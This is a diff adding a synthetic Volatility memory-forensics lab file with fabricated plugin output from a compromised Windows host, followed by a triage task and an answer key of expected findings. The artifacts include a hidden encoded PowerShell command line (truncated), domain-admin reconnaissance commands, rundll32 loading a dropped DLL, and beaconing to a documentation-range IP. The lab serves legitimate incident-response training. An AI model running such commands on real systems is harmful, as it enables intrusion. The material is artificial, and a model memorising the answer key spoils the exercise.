@@ -1,0 +1,127 @@
+============================================================
+ SAMPLE VOLATILITY OUTPUT — LAB 9 (Memory Forensics + AI Triage)
+ v3.1 · synthetic memory dump output for training only
+ Real samples: github.com/volatilityfoundation/volatility/wiki/Memory-Samples
+============================================================
+
+# ============================================================
+# vol.py -f memdump.raw windows.info
+# ============================================================
+Volatility 3 Framework 2.5.0
+Variable                Value
+Kernel Base             0xf800027a8000
+DTB                     0x1ad000
+Symbols                 file:///./symbols/windows/ntkrnlmp.pdb/...
+Is64Bit                 True
+IsPAE                   False
+NtSystemRoot            C:\Windows
+NtProductType           NtProductWinNt
+NtMajorVersion          10
+NtMinorVersion          0
+SystemTime              2026-04-15 03:14:22
+PeRunTime               0x0e9f3a01
+
+# ============================================================
+# vol.py -f memdump.raw windows.pslist
+# ============================================================
+PID    PPID   ImageFileName       Offset(V)        Threads Handles SessionId Wow64 CreateTime
+4      0      System              0xfa800a8c4040   97      542     N/A       False 2026-04-15 02:00:01
+332    4      smss.exe            0xfa8019c47720   2       30      N/A       False 2026-04-15 02:00:01
+408    400    csrss.exe           0xfa801aa5a060   10      481     0         False 2026-04-15 02:00:01
+448    400    wininit.exe         0xfa801ab1a3a0   3       80      0         False 2026-04-15 02:00:01
+504    448    services.exe        0xfa801b4fa040   8       232     0         False 2026-04-15 02:00:02
+512    448    lsass.exe           0xfa801b520060   7       704     0         False 2026-04-15 02:00:02
+1024   504    svchost.exe         0xfa801be1a040   8       375     0         False 2026-04-15 02:00:03
+1456   504    svchost.exe         0xfa801c1d0060   16      521     0         False 2026-04-15 02:00:04
+2104   504    spoolsv.exe         0xfa801cdc6040   13      298     0         False 2026-04-15 02:00:09
+3892   2716   explorer.exe        0xfa801f99a040   45      1350    1         False 2026-04-15 06:42:18
+4128   3892   chrome.exe          0xfa802100a040   42      980     1         False 2026-04-15 06:42:25
+6648   4128   chrome.exe          0xfa8025efa040   12      210     1         False 2026-04-15 06:43:01
+7012   3892   OUTLOOK.EXE         0xfa802701a060   18      610     1         False 2026-04-15 07:14:33
+9244   7012   svchost.exe         0xfa802ccfa040   2       45      1         False 2026-04-15 09:14:22
+9252   9244   powershell.exe      0xfa802cea0060   3       90      1         False 2026-04-15 09:14:23
+9268   9252   cmd.exe             0xfa802cef8040   2       40      1         False 2026-04-15 09:14:25
+9284   9268   rundll32.exe        0xfa802cf04040   2       55      1         False 2026-04-15 09:14:27
+
+# ============================================================
+# vol.py -f memdump.raw windows.netscan
+# ============================================================
+Offset(P)        Proto    LocalAddr     LocalPort  ForeignAddr        ForeignPort  State        PID    Owner            Created
+0x7e2af1d020     TCPv4    10.42.1.55    49874      52.96.10.42        443          ESTABLISHED  4128   chrome.exe       2026-04-15 06:43
+0x7e2bff8d40     TCPv4    10.42.1.55    49880      198.51.100.74      443          ESTABLISHED  9252   powershell.exe   2026-04-15 09:14
+0x7e2bff8e60     TCPv4    10.42.1.55    49881      198.51.100.74      443          ESTABLISHED  9252   powershell.exe   2026-04-15 09:15
+0x7e2bff8f80     TCPv4    10.42.1.55    49882      198.51.100.74      443          ESTABLISHED  9252   powershell.exe   2026-04-15 09:16
+0x7e2bff90a0     TCPv4    10.42.1.55    49883      198.51.100.74      443          ESTABLISHED  9252   powershell.exe   2026-04-15 09:17
+0x7e2bff91c0     TCPv4    10.42.1.55    49884      198.51.100.74      443          ESTABLISHED  9252   powershell.exe   2026-04-15 09:18
+0x7e2bff9460     TCPv4    10.42.1.55    49891      8.8.8.8            53           CLOSED       1456   svchost.exe      2026-04-15 09:00
+
+# ============================================================
+# vol.py -f memdump.raw windows.cmdline
+# ============================================================
+PID    Process            Args
+4128   chrome.exe         "C:\Program Files\Google\Chrome\Application\chrome.exe"
+6648   chrome.exe         "C:\Program Files\Google\Chrome\Application\chrome.exe" --type=renderer
+7012   OUTLOOK.EXE        "C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE"
+9244   svchost.exe        C:\Users\sarah\AppData\Local\Temp\svchost.exe
+9252   powershell.exe     powershell.exe -NoP -W Hidden -EncodedCommand JABjAGwAaQBlAG4AdAAgAD0AIABOAGUAdwAtAE8AYgBqAGUAYwB0ACAAUwBuAGwAaQB...
+9268   cmd.exe            cmd.exe /c "whoami /all && net group \"domain admins\" /domain"
+9284   rundll32.exe       rundll32.exe C:\Users\sarah\AppData\Roaming\winupd.dll,Init
+
+# ============================================================
+# vol.py -f memdump.raw windows.dlllist | grep -i temp
+# ============================================================
+PID    Process          Base               Size       Path
+9244   svchost.exe      0x000007FF12340000 0x12000    C:\Users\sarah\AppData\Local\Temp\svchost.exe
+9244   svchost.exe      0x000007FFA1900000 0x8000     C:\Users\sarah\AppData\Local\Temp\helper32.dll
+9284   rundll32.exe     0x000007FFA1B00000 0x1A000    C:\Users\sarah\AppData\Roaming\winupd.dll
+
+# ============================================================
+# vol.py -f memdump.raw windows.malfind
+# ============================================================
+PID    Process       Start            End              Tag    Hits    Protection         CommitCharge   PrivateMemory
+9244   svchost.exe   0x180000         0x186fff         VadS   1       PAGE_EXECUTE_READWRITE  7         1
+0x180000  4d 5a 90 00 03 00 00 00 04 00 00 00 ff ff 00 00   MZ..............
+0x180010  b8 00 00 00 00 00 00 00 40 00 00 00 00 00 00 00   ........@.......
+9252   powershell.exe 0x2a0000        0x2a3fff         VadS   1       PAGE_EXECUTE_READWRITE  4         1
+
+# ============================================================
+# vol.py -f memdump.raw windows.registry.userassist
+# ============================================================
+Hive Offset    Hive Path                                    Key Path                              Last Write Time
+0xfa800a8c4040 \??\C:\Users\sarah\NTUSER.DAT                ROOT\Software\Microsoft\...\UserAssist\
+                                                            UEME_RUNPATH:winupd.dll               2026-04-15 09:14:27
+                                                            UEME_RUNPATH:svchost.exe (Temp)       2026-04-15 09:14:22
+
+# ============================================================
+# vol.py -f memdump.raw windows.handles --pid 9252 | grep -i mutant
+# ============================================================
+PID    Type     Name
+9252   Mutant   \BaseNamedObjects\Global\BlackEnergy_Mutex_v3
+9252   Mutant   \Sessions\1\BaseNamedObjects\TheUniqueLockOfDoom
+
+# ============================================================
+# YOUR TASK IN LAB 9
+#
+# 1.  Drag this file into Claude Desktop.
+# 2.  Ask:
+#       "I have Volatility output from a possibly-compromised host (PID 9244-9284).
+#        Build me an incident timeline. Identify:
+#          - the suspicious process tree
+#          - C2 IPs + ports
+#          - persistence mechanism
+#          - encoded-command payload (decode it)
+#          - MITRE ATT&CK techniques mapped per finding
+#        Output as a one-page report I can paste into a ticket."
+#
+# 3.  Verify Claude catches:
+#       - Outlook → svchost (in Temp!) → powershell (encoded) → cmd → rundll32
+#         (clear malware drop chain — T1566.001 phishing, T1059.001 PowerShell)
+#       - 198.51.100.74:443 — beacon every 60 sec (5 connections in 5 min) → T1071.001
+#       - winupd.dll in Roaming → registry persistence (T1547)
+#       - "BlackEnergy_Mutex_v3" handle → known malware family signature
+#
+# REAL DUMPS TO PRACTICE ON (in your VM):
+#       - https://github.com/volatilityfoundation/volatility/wiki/Memory-Samples
+#       - https://dfrws.org/forensic-challenges/
+#       - https://www.honeynet.org/challenges/
+# ============================================================
